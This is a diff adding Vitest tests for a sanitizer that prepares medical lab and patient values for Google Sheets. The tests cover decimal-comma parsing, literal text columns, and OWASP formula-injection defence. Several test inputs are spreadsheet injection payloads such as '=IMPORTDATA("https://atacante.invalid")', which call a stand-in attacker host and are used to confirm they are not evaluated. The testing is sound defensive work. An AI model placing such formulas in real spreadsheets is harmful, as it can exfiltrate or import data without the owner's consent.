@@ -1,7 +1,10 @@
 import { describe, it, expect, vi } from 'vitest';
 import { createHmac } from 'node:crypto';
+import { readFileSync } from 'node:fs';
+import { join } from 'node:path';
 import {
   ACCIONES,
+  COLUMNAS_TEXTO_LITERAL_HOJA,
   MAX_BASE64_CARACTERES,
   MAX_DOCUMENTO_BYTES,
   exigeAcceso,
@@ -22,6 +25,7 @@ import {
   leerSolicitud,
   limpiarBase64Documento,
   necesitaEscapeFormula,
+  prepararCeldaParaHoja,
   prepararEventoCalendarioCita,
   resolverDocumentoAutorizado,
   revisionDesde,
@@ -701,6 +705,64 @@ describe('Fase 1 · sanitización OWASP anti-Formula Injection en Google Sheets'
       '\'=IMPORTDATA("https://x.invalid")',
     ]);
     expect(escrita.map((c) => simularSetGetValuesSheets(c).leidoEnGetValues)).toEqual(fila);
+  });
+
+  it('Fase A · prepararCeldaParaHoja protege coma decimal (14,4 / 5,84), textos literales y OWASP sin apóstrofos fantasma bajo General', () => {
+    // 1 · En EXAMENES_RESULTADOS.valor los números se guardan como `number` real (cero autoconversión a fecha)
+    expect(prepararCeldaParaHoja('EXAMENES_RESULTADOS', 'valor', '14,4')).toBe(14.4);
+    expect(typeof prepararCeldaParaHoja('EXAMENES_RESULTADOS', 'valor', '14,4')).toBe('number');
+    expect(prepararCeldaParaHoja('EXAMENES_RESULTADOS', 'valor', '14.4')).toBe(14.4);
+    expect(prepararCeldaParaHoja('EXAMENES_RESULTADOS', 'valor', '5,84')).toBe(5.84);
+
+    // 2 · Cualitativos y razones en valor no se convierten ni ejecutan fórmulas
+    expect(simularSetGetValuesSheets(prepararCeldaParaHoja('EXAMENES_RESULTADOS', 'valor', 'Negativo'))).toEqual({
+      formulaEvaluada: false,
+      leidoEnGetValues: 'Negativo',
+    });
+    expect(simularSetGetValuesSheets(prepararCeldaParaHoja('EXAMENES_RESULTADOS', 'valor', '1:160'))).toEqual({
+      formulaEvaluada: false,
+      leidoEnGetValues: '1:160',
+    });
+    expect(simularSetGetValuesSheets(prepararCeldaParaHoja('EXAMENES_RESULTADOS', 'valor', '=IMPORTDATA("https://atacante.invalid")'))).toEqual({
+      formulaEvaluada: false,
+      leidoEnGetValues: '=IMPORTDATA("https://atacante.invalid")',
+    });
+
+    // 3 · Columnas textuales protegidas (rangos, fechas, teléfonos) conservan lectura exacta sin apóstrofos fantasma
+    expect(COLUMNAS_TEXTO_LITERAL_HOJA).toContain('rango_referencia');
+    expect(COLUMNAS_TEXTO_LITERAL_HOJA).toContain('fecha');
+    const casosLiteral = [
+      ['EXAMENES_RESULTADOS', 'rango_referencia', '70 - 100'],
+      ['EXAMENES_RESULTADOS', 'rango_referencia', '<= 20'],
+      ['EXAMENES_RESULTADOS', 'rango_referencia', '< 5.7: Normal [NORMAL] | 5.7 - 6.4: Pre-diabetes [PRECAUCION]'],
+      ['EXAMENES', 'fecha', '2026-04-14'],
+      ['PERFIL_HUMANO', 'fecha_nacimiento', '1985-06-20'],
+      ['PERFIL_HUMANO', 'telefono_emergencia', '+57 3001234567'],
+      ['EXAMENES_RESULTADOS', 'rango_referencia', '=IMPORTDATA("https://atacante.invalid")'],
+      ['PACIENTES', 'notas', '-2 kg'],
+    ] as const;
+
+    for (const [tabla, col, orig] of casosLiteral) {
+      const prep = prepararCeldaParaHoja(tabla, col, orig);
+      const res = simularSetGetValuesSheets(prep);
+      expect(res.formulaEvaluada, `${tabla}.${col}`).toBe(false);
+      expect(res.leidoEnGetValues, `${tabla}.${col}`).toBe(orig);
+    }
+  });
+
+  it('Fase A · Router.gs aplica setNumberFormat(General) ANTES de setValues y usa prepararCeldaParaHoja/sanitizarFilaHoja', () => {
+    const routerGs = readFileSync(join(process.cwd(), 'apps-script', 'plantilla', 'Router.gs'), 'utf8');
+    const despachoGs = readFileSync(join(process.cwd(), 'apps-script', 'plantilla', 'Despacho.gs'), 'utf8');
+    const idxPrep = despachoGs.indexOf('function prepararCeldaParaHoja(');
+    const idxFila = routerGs.indexOf('sanitizarFilaHoja(fila, tabla, encabezados)');
+    const idxFmt = routerGs.indexOf("setNumberFormat('General')");
+    const idxSet = routerGs.indexOf('.setValues(matriz)');
+    expect(idxPrep).toBeGreaterThan(-1);
+    expect(idxFila).toBeGreaterThan(-1);
+    expect(idxFmt).toBeGreaterThan(-1);
+    expect(idxSet).toBeGreaterThan(-1);
+    expect(idxFmt).toBeLessThan(idxSet);
+    expect(routerGs).not.toMatch(/setNumberFormat\s*\(\s*['"]@['"]\s*\)/);
   });
 });
 
